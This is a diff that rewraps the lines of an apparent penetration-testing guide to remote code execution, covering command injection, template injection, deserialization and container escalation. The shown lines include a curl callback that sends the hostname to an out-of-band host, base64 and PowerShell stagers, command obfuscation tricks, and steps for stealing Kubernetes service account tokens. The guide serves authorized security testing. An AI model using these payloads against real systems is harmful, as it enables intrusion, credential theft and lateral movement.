@@ -5,7 +5,10 @@ description: RCE testing covering command injection, deserialization, template i
 
 # RCE
 
-Remote code execution leads to full server control when input reaches code execution primitives: OS command wrappers, dynamic evaluators, template engines, deserializers, media pipelines, and build/runtime tooling. Focus on quiet, portable oracles and chain to stable shells only when needed.
+Remote code execution leads to full server control when input reaches code
+execution primitives: OS command wrappers, dynamic evaluators, template engines,
+deserializers, media pipelines, and build/runtime tooling. Focus on quiet,
+portable oracles and chain to stable shells only when needed.
 
 ## Attack Surface
 
@@ -90,7 +93,8 @@ curl https://xyz.oast.fun/$(hostname)
 
 **Argument Injection**
 
-- Inject flags/filenames into CLI arguments (e.g., `--output=/tmp/x`, `--config=`)
+- Inject flags/filenames into CLI arguments (e.g., `--output=/tmp/x`,
+  `--config=`)
 - Break out of quoted segments by alternating quotes and escapes
 - Environment expansion: `$PATH`, `${HOME}`, command substitution
 - Windows: `%TEMP%`, `!VAR!`, PowerShell `$(...)`
@@ -107,11 +111,13 @@ curl https://xyz.oast.fun/$(hostname)
 - Token splitting: `w'h'o'a'm'i`, `w"h"o"a"m"i`
 - Variable building: `a=i;b=d; $a$b`
 - Base64 stagers: `echo payload | base64 -d | sh`
-- PowerShell: `IEX([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String(...)))`
+- PowerShell:
+  `IEX([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String(...)))`
 
 ### Template Injection
 
-Identify server-side template engines: Jinja2/Twig/Blade/Freemarker/Velocity/Thymeleaf/EJS/Handlebars/Pug
+Identify server-side template engines:
+Jinja2/Twig/Blade/Freemarker/Velocity/Thymeleaf/EJS/Handlebars/Pug
 
 **Minimal Probes**
 
@@ -203,7 +209,8 @@ pop graphic-context
 
 **Kubernetes**
 
-- Steal service account token from `/var/run/secrets/kubernetes.io/serviceaccount`
+- Steal service account token from
+  `/var/run/secrets/kubernetes.io/serviceaccount`
 - Query API for pods/secrets; enumerate RBAC
 - Talk to kubelet on 10250/10255; exec into pods
 - Escalate via privileged pods, hostPath mounts, or daemonsets
@@ -238,42 +245,55 @@ pop graphic-context
 
 ## Testing Methodology
 
-1. **Identify sinks** - Command wrappers, template rendering, deserialization, file converters, report generators, plugin hooks
-2. **Establish oracle** - Timing, DNS/HTTP callbacks, or deterministic output diffs (length/ETag)
-3. **Confirm context** - User, working directory, PATH, shell, SELinux/AppArmor, containerization
+1. **Identify sinks** - Command wrappers, template rendering, deserialization,
+   file converters, report generators, plugin hooks
+2. **Establish oracle** - Timing, DNS/HTTP callbacks, or deterministic output
+   diffs (length/ETag)
+3. **Confirm context** - User, working directory, PATH, shell, SELinux/AppArmor,
+   containerization
 4. **Map boundaries** - Read/write locations, outbound egress
-5. **Progress to control** - File write, scheduled execution, service restart hooks
+5. **Progress to control** - File write, scheduled execution, service restart
+   hooks
 
 ## Validation
 
 1. Provide a minimal, reliable oracle (DNS/HTTP/timing) proving code execution
 2. Show command context (uid, gid, cwd, env) and controlled output
 3. Demonstrate persistence or file write under application constraints
-4. If containerized, prove boundary crossing attempts (host files, kube APIs) and whether they succeed
+4. If containerized, prove boundary crossing attempts (host files, kube APIs)
+   and whether they succeed
 5. Keep PoCs minimal and reproducible across runs and transports
 
 ## False Positives
 
 - Only crashes or timeouts without controlled behavior
-- Filtered execution of a limited command subset with no attacker-controlled args
-- Sandboxed interpreters executing in a restricted VM with no IO or process spawn
+- Filtered execution of a limited command subset with no attacker-controlled
+  args
+- Sandboxed interpreters executing in a restricted VM with no IO or process
+  spawn
 - Simulated outputs not derived from executed commands
 
 ## Impact
 
-- Remote system control under application user; potential privilege escalation to root
-- Data theft, encryption/signing key compromise, supply-chain insertion, lateral movement
+- Remote system control under application user; potential privilege escalation
+  to root
+- Data theft, encryption/signing key compromise, supply-chain insertion, lateral
+  movement
 - Cluster compromise when combined with container/Kubernetes misconfigurations
 
 ## Pro Tips
 
 1. Prefer OAST oracles; avoid long sleeps—short gated delays reduce noise
-2. When command injection is weak, pivot to file write or deserialization/SSTI paths
-3. Treat converters/renderers as first-class sinks; many run out-of-process with powerful delegates
-4. For Java/.NET, enumerate classpaths/assemblies and known gadgets; verify with out-of-band payloads
+2. When command injection is weak, pivot to file write or deserialization/SSTI
+   paths
+3. Treat converters/renderers as first-class sinks; many run out-of-process with
+   powerful delegates
+4. For Java/.NET, enumerate classpaths/assemblies and known gadgets; verify with
+   out-of-band payloads
 5. Confirm environment: PATH, shell, umask, SELinux/AppArmor, container caps
 6. Keep payloads portable (POSIX/BusyBox/PowerShell) and minimize dependencies
-7. Document the smallest exploit chain that proves durable impact; avoid unnecessary shell drops
+7. Document the smallest exploit chain that proves durable impact; avoid
+   unnecessary shell drops
 
 ## Tooling
 
@@ -284,4 +304,6 @@ pop graphic-context
 
 ## Summary
 
-RCE is a property of the execution boundary. Find the sink, establish a quiet oracle, and escalate to durable control only as far as necessary. Validate across transports and environments; defenses often differ per code path.
+RCE is a property of the execution boundary. Find the sink, establish a quiet
+oracle, and escalate to durable control only as far as necessary. Validate
+across transports and environments; defenses often differ per code path.
